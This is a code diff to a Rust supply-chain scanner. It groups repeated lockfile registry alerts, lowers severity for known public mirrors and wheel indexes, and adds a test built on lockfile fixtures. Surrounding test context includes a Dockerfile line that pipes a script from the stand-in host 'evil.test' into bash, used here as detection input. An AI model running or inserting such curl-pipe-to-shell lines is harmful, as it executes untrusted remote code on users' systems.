@@ -1,4 +1,4 @@
-use std::collections::HashSet;
+use std::collections::{BTreeMap, HashSet};
 use std::sync::LazyLock;
 
 use regex::Regex;
@@ -109,7 +109,125 @@ pub fn scan_content(rel_path: &str, content: &str) -> Vec<Finding> {
         SupplyChainKind::CargoLock => scan_cargo_lock(rel_path, content, &mut findings),
         SupplyChainKind::Dockerfile => scan_dockerfile(rel_path, content, &mut findings),
     }
-    findings
+    consolidate_lockfile_registry_findings(findings)
+}
+
+fn consolidate_lockfile_registry_findings(findings: Vec<Finding>) -> Vec<Finding> {
+    // Group repeated `supply-chain/lockfile-unexpected-registry` findings within the same
+    // lockfile by `(host, severity)` so a mirror-generated lockfile produces one clear
+    // summary instead of hundreds/thousands of identical alerts.
+    let mut passthrough = Vec::new();
+    let mut grouped: BTreeMap<(String, Severity), Vec<Finding>> = BTreeMap::new();
+
+    for f in findings {
+        if f.rule_id == "supply-chain/lockfile-unexpected-registry"
+            && let Some(host) = f
+                .details
+                .as_ref()
+                .and_then(|d| d.get("host"))
+                .and_then(Value::as_str)
+        {
+            grouped
+                .entry((host.to_string(), f.severity))
+                .or_default()
+                .push(f);
+        } else {
+            passthrough.push(f);
+        }
+    }
+
+    for ((host, severity), mut group) in grouped {
+        if group.len() == 1 {
+            passthrough.push(group.remove(0));
+            continue;
+        }
+
+        let count = group.len();
+        let mut first = group.remove(0);
+        let mut sample_pkgs: Vec<String> = Vec::new();
+        if let Some(pkg) = first
+            .details
+            .as_ref()
+            .and_then(|d| d.get("package"))
+            .and_then(Value::as_str)
+        {
+            sample_pkgs.push(pkg.to_string());
+        }
+        for other in &group {
+            if sample_pkgs.len() >= 5 {
+                break;
+            }
+            if let Some(pkg) = other
+                .details
+                .as_ref()
+                .and_then(|d| d.get("package"))
+                .and_then(Value::as_str)
+                && !sample_pkgs.iter().any(|p| p == pkg)
+            {
+                sample_pkgs.push(pkg.to_string());
+            }
+        }
+
+        let ecosystem = first
+            .details
+            .as_ref()
+            .and_then(|d| d.get("ecosystem"))
+            .and_then(Value::as_str)
+            .unwrap_or("package")
+            .to_string();
+        let lockfile = first
+            .details
+            .as_ref()
+            .and_then(|d| d.get("lockfile"))
+            .and_then(Value::as_str)
+            .unwrap_or_else(|| first.path.rsplit('/').next().unwrap_or(&first.path))
+            .to_string();
+        let first_resolved = first
+            .details
+            .as_ref()
+            .and_then(|d| d.get("resolved"))
+            .and_then(Value::as_str)
+            .unwrap_or("")
+            .to_string();
+        let sample_display = sample_pkgs
+            .iter()
+            .map(|p| format!("`{p}`"))
+            .collect::<Vec<_>>()
+            .join(", ");
+
+        first.title = match severity {
+            Severity::Critical => {
+                format!("Plaintext HTTP package URLs (`{host}`) for {count} packages in {lockfile}")
+            }
+            Severity::Medium => {
+                format!("Public mirror host `{host}` for {count} packages in {lockfile}")
+            }
+            _ => {
+                format!("Unexpected non-registry host `{host}` for {count} packages in {lockfile}")
+            }
+        };
+        first.message = match severity {
+            Severity::Critical => format!(
+                "{count} dependencies in `{lockfile}` (e.g., {sample_display}) resolve over unencrypted HTTP from `{host}` (first: `{}`), enabling MITM package substitution.",
+                truncate_snippet(&first_resolved, 120)
+            ),
+            Severity::Medium => format!(
+                "{count} dependencies in `{lockfile}` (e.g., {sample_display}) resolve via known public mirror `{host}` instead of the official {ecosystem} registry.",
+            ),
+            _ => format!(
+                "{count} dependencies in `{lockfile}` (e.g., {sample_display}) resolve from unexpected host `{host}` (first: `{}`) instead of the official {ecosystem} registry.",
+                truncate_snippet(&first_resolved, 120)
+            ),
+        };
+        if let Some(obj) = first.details.as_mut().and_then(Value::as_object_mut) {
+            obj.insert("affected_count".to_string(), json!(count));
+            obj.insert("sample_packages".to_string(), json!(sample_pkgs));
+        }
+
+        passthrough.push(first);
+    }
+
+    passthrough
 }
 
 /// Scan a standalone shell command string (e.g., from an AI coding agent `PreToolUse` /
@@ -540,13 +658,22 @@ fn scan_python_requirements(rel_path: &str, content: &str, out: &mut Vec<Finding
             let is_plaintext_remote = is_insecure_http_url(raw_url);
 
             if flag == "--extra-index-url" {
+                let extra_host = extract_url_host(raw_url);
+                let is_known_wheel_index = !is_plaintext_remote
+                    && extra_host
+                        .as_deref()
+                        .is_some_and(|h| KNOWN_PYTHON_WHEEL_INDEX_HOSTS.contains(&h));
                 let severity = if is_plaintext_remote {
                     Severity::Critical
+                } else if is_known_wheel_index {
+                    Severity::Low
                 } else {
                     Severity::High
                 };
                 let title = if is_plaintext_remote {
                     "Plaintext `--extra-index-url` in Python requirements (dependency confusion + MITM)"
+                } else if is_known_wheel_index {
+                    "Python `--extra-index-url` points to a public binary-wheel index"
                 } else {
                     "Python `--extra-index-url` enables dependency confusion attacks"
                 };
@@ -606,8 +733,23 @@ fn scan_python_requirements(rel_path: &str, content: &str, out: &mut Vec<Finding
     }
 }
 
-const OFFICIAL_NPM_REGISTRY_HOSTS: &[&str] = &["registry.npmjs.org", "registry.yarnpkg.com"];
+const OFFICIAL_NPM_REGISTRY_HOSTS: &[&str] = &[
+    "registry.npmjs.org",
+    "registry.yarnpkg.com",
+    "codeload.github.com",
+];
 const OFFICIAL_PYPI_HOSTS: &[&str] = &["pypi.org", "files.pythonhosted.org", "pypi.python.org"];
+const KNOWN_PYTHON_WHEEL_INDEX_HOSTS: &[&str] = &["download.pytorch.org", "pypi.nvidia.com"];
+const KNOWN_PUBLIC_HTTPS_MIRROR_HOSTS: &[&str] = &[
+    "registry.npmmirror.com",
+    "registry.npm.taobao.org",
+    "mirrors.aliyun.com",
+    "pypi.tuna.tsinghua.edu.cn",
+    "mirrors.cloud.tencent.com",
+    "mirror.sjtu.edu.cn",
+    "download.pytorch.org",
+    "npm.pkg.github.com",
+];
 
 static LOCKFILE_URL_RE: LazyLock<Regex> =
     LazyLock::new(|| Regex::new(r#"https?://[^\s"'`,)}\]]+"#).unwrap());
@@ -882,12 +1024,22 @@ fn check_lockfile_registry_url(
         return;
     }
 
+    let is_known_mirror = is_https && KNOWN_PUBLIC_HTTPS_MIRROR_HOSTS.contains(&host.as_str());
     let (severity, title, message) = if is_http {
         (
             Severity::Critical,
             format!("Plaintext HTTP package URL for `{pkg_name}` in {lockfile_name}"),
             format!(
                 "Dependency `{pkg_name}` resolves over unencrypted HTTP (`{}`), enabling MITM package substitution.",
+                truncate_snippet(trimmed, 140)
+            ),
+        )
+    } else if is_known_mirror {
+        (
+            Severity::Medium,
+            format!("Public mirror host `{host}` for `{pkg_name}` in {lockfile_name}"),
+            format!(
+                "Dependency `{pkg_name}` resolves via known public mirror `{host}` (`{}`) instead of the official {ecosystem} registry.",
                 truncate_snippet(trimmed, 140)
             ),
         )
@@ -1369,12 +1521,22 @@ fn check_npm_resolved_url(
         return;
     }
 
+    let is_known_mirror = is_https && KNOWN_PUBLIC_HTTPS_MIRROR_HOSTS.contains(&host.as_str());
     let (severity, title, message) = if is_http {
         (
             Severity::Critical,
             format!("Plaintext HTTP tarball URL for `{pkg_name}` in package-lock.json"),
             format!(
                 "Dependency `{pkg_name}` resolves over unencrypted HTTP (`{}`), enabling MITM tarball substitution.",
+                truncate_snippet(trimmed, 140)
+            ),
+        )
+    } else if is_known_mirror {
+        (
+            Severity::Medium,
+            format!("Public mirror tarball host `{host}` for `{pkg_name}` in package-lock.json"),
+            format!(
+                "Dependency `{pkg_name}` resolves via known public mirror `{host}` (`{}`) instead of the official npm registry.",
                 truncate_snippet(trimmed, 140)
             ),
         )
@@ -2127,5 +2289,62 @@ RUN curl -fsSL https://evil.test/install.sh | bash
             rule_ids.contains(&"supply-chain/dockerfile-shell-exec"),
             "missing shell-exec: {findings:?}"
         );
+    }
+
+    #[test]
+    fn groups_lockfile_mirrors_allows_codeload_and_downgrades_pytorch_wheel_index() {
+        let lock = r#"{
+  "name": "demo",
+  "lockfileVersion": 3,
+  "packages": {
+    "": { "name": "demo", "version": "1.0.0" },
+    "node_modules/a": {
+      "version": "1.0.0",
+      "resolved": "https://registry.npmmirror.com/a/-/a-1.0.0.tgz"
+    },
+    "node_modules/b": {
+      "version": "1.0.0",
+      "resolved": "https://registry.npmmirror.com/b/-/b-1.0.0.tgz"
+    },
+    "node_modules/gh-tarball": {
+      "version": "1.0.0",
+      "resolved": "https://codeload.github.com/org/repo/tar.gz/abc123"
+    },
+    "node_modules/ip-a": {
+      "version": "1.0.0",
+      "resolved": "https://27.17.3.62/ip-a-1.0.0.tgz"
+    },
+    "node_modules/ip-b": {
+      "version": "1.0.0",
+      "resolved": "https://27.17.3.62/ip-b-1.0.0.tgz"
+    }
+  }
+}"#;
+        let findings = scan_content("package-lock.json", lock);
+        assert_eq!(
+            findings.len(),
+            2,
+            "expected 2 grouped findings: {findings:?}"
+        );
+
+        let mirror = findings
+            .iter()
+            .find(|f| f.details.as_ref().unwrap()["host"] == "registry.npmmirror.com")
+            .expect("mirror finding");
+        assert_eq!(mirror.severity, Severity::Medium);
+        assert_eq!(mirror.details.as_ref().unwrap()["affected_count"], 2);
+
+        let raw_ip = findings
+            .iter()
+            .find(|f| f.details.as_ref().unwrap()["host"] == "27.17.3.62")
+            .expect("raw ip finding");
+        assert_eq!(raw_ip.severity, Severity::High);
+        assert_eq!(raw_ip.details.as_ref().unwrap()["affected_count"], 2);
+
+        let pytorch_reqs =
+            "--extra-index-url https://download.pytorch.org/whl/cu128\ntorch==2.6.0\n";
+        let py_findings = scan_content("requirements.txt", pytorch_reqs);
+        assert_eq!(py_findings.len(), 1);
+        assert_eq!(py_findings[0].severity, Severity::Low);
     }
 }
